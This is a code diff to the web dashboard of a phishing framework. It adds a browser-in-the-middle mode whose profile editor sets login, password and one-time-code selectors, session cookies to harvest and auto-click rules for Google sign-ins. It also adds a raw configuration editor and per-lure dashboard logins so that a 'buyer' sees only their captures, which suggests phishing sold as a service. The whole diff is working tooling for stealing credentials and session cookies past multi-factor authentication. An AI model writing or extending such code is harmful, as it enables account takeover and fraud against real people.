@@ -82,6 +82,7 @@ async function mgPhishlets() {
   d.phishlets.forEach(function (p) {
     h += '<div class="card"><div class="card-head"><h3>' + esc(p.name) + ' ' +
       (p.enabled ? '<span class="badge ok">enabled</span>' : '<span class="badge mut">disabled</span>') +
+      (p.bitm ? ' <span class="badge acc">BitM</span>' : '') +
       (p.hidden ? ' <span class="badge warn">hidden</span>' : '') + '</h3></div>' +
       '<div style="padding:14px 16px"><div class="kv">' +
         '<span class="k">Hostname</span><span class="v">' + esc(p.hostname || '-') + '</span>' +
@@ -95,8 +96,9 @@ async function mgPhishlets() {
         '<button class="btn sm" data-act="mg-pl-hostname" data-id="' + esc(p.name) + '">Hostname</button>' +
         '<button class="btn sm" data-act="mg-pl-unauth" data-id="' + esc(p.name) + '">unauth_url</button>' +
         '<button class="btn sm" data-act="mg-pl-hide" data-id="' + esc(p.name) + '">' + (p.hidden ? 'Unhide' : 'Hide') + '</button>' +
+        '<button class="btn sm" data-act="mg-pl-bitm" data-id="' + esc(p.name) + '">BitM profile</button>' +
         '<button class="btn sm" data-act="mg-pl-reload" data-id="' + esc(p.name) + '">Reload</button>' +
-        '<button class="btn sm" data-act="mg-pl-yaml" data-id="' + esc(p.name) + '">YAML</button>' +
+        '<button class="btn sm" data-act="mg-pl-yaml" data-id="' + esc(p.name) + '">Edit YAML</button>' +
         '<button class="btn sm" data-act="mg-pl-dns" data-id="' + esc(p.name) + '">DNS</button>' +
       '</div></div></div>';
   });
@@ -220,6 +222,7 @@ async function mgConfig() {
       [['off', 'off - plain subdomain links'], ['on', 'on - redirect pages may use a workers.dev link']],
       'Default for the optional Cloudflare front. A redirect page can override it per page in its editor. Deploy or update the Worker from the Cloudflare tab of the server. off leaves every link exactly as it is today.') +
     sw('block_vpn', 'blockvpn', g.block_vpn) +
+    f('BitM max browsers', 'bitm_max_sessions', g.bitm_max_sessions, '1-32 concurrent Chrome instances (one per BitM visitor, ~350-400 MB each). 0 = default 3.', 'number') +
     '<div class="row"><div class="field"><label>Telegram chat id</label><input data-mcfg="chatid" value="' + esc(t.chatid) + '"></div>' +
     '<div class="field"><label>Telegram token</label><input data-mcfg="teletoken" placeholder="' + esc(t.token_set ? 'saved' : '') + '"></div></div>' +
     '<div class="actions mb14"><button class="btn sm" data-act="mg-tg-test">Telegram test</button>' +
@@ -322,7 +325,91 @@ Object.assign(ACTIONS, {
   'mg-pl-hide': function (id) { run(async function () { await API.post(ep('phishlets/' + enc(id) + '/hide'), {}); mgRefresh(); }); },
   'mg-pl-reload': function (id) { run(async function () { await API.post(ep('phishlets/' + enc(id) + '/reload')); toast(id + ' reloaded', 'ok'); mgRefresh(); }); },
   'mg-pl-refresh': function () { run(async function () { var r = await API.post(ep('phishlets/refresh')); toast('refreshed ' + ((r.refreshed || []).length), 'ok'); mgRefresh(); }); },
-  'mg-pl-yaml': function (id) { run(async function () { var d = await API.get(ep('phishlets/' + enc(id) + '/yaml')); openModal('⬡ ' + esc(id) + '.yaml', '<div class="log" style="max-height:60vh">' + esc(d.yaml) + '</div>'); }); },
+  'mg-pl-yaml': function (id) { run(async function () {
+    var d = await API.get(ep('phishlets/' + enc(id) + '/yaml'));
+    openModal('⬡ ' + esc(id) + '.yaml',
+      '<div id="mgPlYamlErr" style="color:var(--err);margin-bottom:10px"></div>' +
+      '<textarea id="mgPlYaml" spellcheck="false" style="width:100%;height:56vh;font-family:var(--mono);font-size:12px;white-space:pre;overflow:auto">' + esc(d.yaml) + '</textarea>' +
+      '<div class="actions mt14"><button class="btn primary" data-act="mg-pl-yamlsave" data-id="' + esc(id) + '">Save &amp; reload</button>' +
+      '<span class="hint" style="margin-left:8px">Validated by the engine; parse errors are shown here and nothing is saved until it parses.</span></div>');
+  }); },
+  'mg-pl-yamlsave': function (id) { run(async function () {
+    var ta = document.getElementById('mgPlYaml'), err = document.getElementById('mgPlYamlErr');
+    if (!ta) return;
+    if (err) err.textContent = '';
+    try {
+      await API.post(ep('phishlets/' + enc(id) + '/yaml'), { yaml: ta.value });
+      toast(id + ' saved + reloaded', 'ok'); closeModal(); mgRefresh();
+    } catch (e) { if (err) err.textContent = e.message || String(e); else throw e; }
+  }); },
+  'mg-pl-bitm': function (id) { run(async function () {
+    var d = await API.get(ep('phishlets/' + enc(id) + '/bitm'));
+    var sel = d.selectors || {}, defs = d.defaults || {};
+    function ta(k, label, hint) {
+      var v = (sel[k] || []).join('\n');
+      var ph = (defs[k] || []).join('\n');
+      return '<div class="field"><label>' + esc(label) + '</label><textarea data-mbelt="sel:' + k + '" rows="2" placeholder="' + esc(ph) + '" style="font-family:var(--mono);font-size:12px">' + esc(v) + '</textarea>' + (hint ? '<span class="hint">' + esc(hint) + '</span>' : '') + '</div>';
+    }
+    function list(idn, label, vals, hint) {
+      return '<div class="field"><label>' + esc(label) + '</label><textarea id="' + idn + '" rows="2" style="font-family:var(--mono);font-size:12px">' + esc((vals || []).join('\n')) + '</textarea>' + (hint ? '<span class="hint">' + esc(hint) + '</span>' : '') + '</div>';
+    }
+    var rules = (d.auto || []).map(function (r) { return mgBitmRow(r); }).join('');
+    openModal('BitM profile · ' + esc(id),
+      '<div id="mgBitmErr" style="color:var(--err);margin-bottom:10px"></div>' +
+      '<label class="switch mb14"><input type="checkbox" id="mgB_on"' + (d.bitm ? ' checked' : '') + '><span class="track"></span><span class="muted">Use BitM transport for this phishlet</span></label>' +
+      '<div class="row">' + ta('user', 'User selector') + ta('pass', 'Password selector') + '</div>' +
+      '<div class="row">' + ta('next', 'Next/submit selector') + ta('otp', 'OTP selector') + '</div>' +
+      list('mgB_cookie_urls', 'Cookie URLs (one per line)', d.cookie_urls, 'pages whose cookies are polled; empty = Google defaults') +
+      list('mgB_auth_cookies', 'Required auth cookies (one per line)', d.auth_cookies, 'session is only usable when all of these are present') +
+      list('mgB_cookie_domains', 'Cookie domains (one per line)', d.cookie_domains, 'extra domains allowed into the capture') +
+      '<div class="field"><label>Auto-start / friction rules</label><span class="hint">when a page matches (text and/or url regex), click the element matching the click regex after delay ms</span></div>' +
+      '<div id="mgBAuto">' + rules + '</div>' +
+      '<div class="actions mb14"><button class="btn sm" data-act="mg-bitm-addrule">+ Add rule</button></div>' +
+      '<div class="field"><label>Done URL</label><input id="mgB_done" value="' + esc(d.done_url || '') + '" placeholder="https://provider.example/"><span class="hint">optional: hand the viewer here after login freezes; empty uses the built-in done page</span></div>' +
+      '<div class="actions"><button class="btn primary" data-act="mg-pl-bitm-save" data-id="' + esc(id) + '">Save profile</button></div>');
+  }); },
+  'mg-pl-bitm-save': function (id) { run(async function () {
+    var err = document.getElementById('mgBitmErr');
+    if (err) err.textContent = '';
+    function lines(el) { return el ? el.value.split('\n').map(function (x) { return x.trim(); }).filter(function (x) { return x; }) : []; }
+    var sel = {};
+    $$('[data-mbelt]').forEach(function (el) {
+      var k = el.getAttribute('data-mbelt').split(':')[1];
+      sel[k] = lines(el);
+    });
+    var auto = $$('#mgBAuto .mgBArow').map(function (row) {
+      return {
+        text: (row.querySelector('.mgBAtext') || {}).value || '',
+        url: (row.querySelector('.mgBAurl') || {}).value || '',
+        click: (row.querySelector('.mgBAclick') || {}).value || '',
+        delay: parseInt((row.querySelector('.mgBAdelay') || {}).value || '600', 10) || 600
+      };
+    });
+    var body = {
+      bitm: !!(document.getElementById('mgB_on') || {}).checked,
+      selectors: sel,
+      cookie_urls: lines(document.getElementById('mgB_cookie_urls')),
+      auth_cookies: lines(document.getElementById('mgB_auth_cookies')),
+      cookie_domains: lines(document.getElementById('mgB_cookie_domains')),
+      auto: auto,
+      done_url: ((document.getElementById('mgB_done') || {}).value || '').trim()
+    };
+    try {
+      await API.post(ep('phishlets/' + enc(id) + '/bitm'), body);
+      toast(id + ' BitM profile saved', 'ok'); closeModal(); mgRefresh();
+    } catch (e) { if (err) err.textContent = e.message || String(e); else throw e; }
+  }); },
+  'mg-bitm-addrule': function () {
+    var box = document.getElementById('mgBAuto');
+    if (!box) return;
+    var d = document.createElement('div');
+    d.innerHTML = mgBitmRow({});
+    box.appendChild(d.firstChild);
+  },
+  'mg-bitm-rmrule': function (id, el) {
+    var row = el && el.closest ? el.closest('.mgBArow') : null;
+    if (row) row.remove();
+  },
   'mg-pl-dns': function (id) { run(async function () { var d = await API.get(ep('phishlets/' + enc(id) + '/hosts')); var r = (d.records || []).map(function (x) { return '<div class="mono">' + esc(x.type) + '  ' + esc(x.name) + '  →  ' + esc(x.value) + '</div>'; }).join('') || '<span class="dim">no hostname</span>'; openModal('DNS · ' + esc(id), r); }); },
   'mg-pl-hostname': function (id) { run(async function () { var d = await API.get(ep('phishlets')); var p = d.phishlets.find(function (x) { return x.name === id; }); mgPrompt('Hostname · ' + esc(id), 'Base hostname', p ? p.hostname : '', 'mg-pl-hostname-save', id); }); },
   'mg-pl-hostname-save': function (id) { var v = mgVal(); run(async function () { await API.post(ep('phishlets/' + enc(id) + '/hostname'), { hostname: v }); closeModal(); mgRefresh(); }); },
@@ -438,6 +525,17 @@ Object.assign(ACTIONS, {
 function enc(s) { return encodeURIComponent(s); }
 function mgValId(id) { var e = document.getElementById(id); return e ? e.value.trim() : ''; }
 
+function mgBitmRow(r) {
+  r = r || {};
+  return '<div class="mgBArow row mb8">' +
+    '<div class="field"><label>Text regex</label><input class="mgBAtext" value="' + esc(r.text || '') + '" placeholder="Continue with Google"></div>' +
+    '<div class="field"><label>URL regex</label><input class="mgBAurl" value="' + esc(r.url || '') + '"></div>' +
+    '<div class="field"><label>Click regex</label><input class="mgBAclick" value="' + esc(r.click || '') + '" placeholder="Continue"></div>' +
+    '<div class="field" style="max-width:110px"><label>Delay ms</label><input class="mgBAdelay" type="number" value="' + esc(r.delay || 600) + '"></div>' +
+    '<button class="btn xs sm danger" data-act="mg-bitm-rmrule" title="Remove rule">✕</button>' +
+  '</div>';
+}
+
 function mgNewLure(auto, sub) {
   run(async function () {
     var d = await API.get(ep('phishlets'));
@@ -461,6 +559,8 @@ function mgEditLure(l) {
     s('login_prompt', 'login_prompt', l.login_prompt,
       [['', 'inherit global'], ['login', 'login - always ask'], ['select_account', 'select_account - account picker'], ['off', 'off - never prompt']],
       'empty = use the global setting; returning-visitor lures want select_account') +
+    f('Dashboard user (Basic Auth)', 'view_user', l.view_user, 'set both user + password to let a buyer open the dashboard with these credentials and see only this lure (no query key)') +
+    f('Dashboard password (Basic Auth)', 'view_pass', l.view_pass, '') +
     (function () {
       var link = l.link || '';
       var tpl = link + (link.indexOf('?') >= 0 ? '&' : '?') + 'login_hint={email}';
